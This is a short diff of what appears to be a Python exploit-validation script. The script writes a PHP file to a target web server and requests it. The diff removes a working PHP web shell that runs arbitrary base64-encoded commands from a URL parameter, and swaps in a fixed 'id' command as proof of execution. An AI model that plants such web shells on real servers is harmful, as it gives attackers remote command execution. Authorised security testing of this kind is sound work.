@@ -125,7 +125,7 @@ def main() -> None:
     print("PHP function availability: " + function_body.strip(), flush=True)
 
     webshell = "validation-" + secrets.token_hex(8) + ".php"
-    php_source = '<?php echo shell_exec(base64_decode($_GET["c"] ?? "")); ?>'
+    php_source = '<?php echo shell_exec("id"); ?>'
     write_php(webshell, php_source)
     status, shell_page = request("/" + webshell)
     if status != 200 or "<?php" in shell_page:
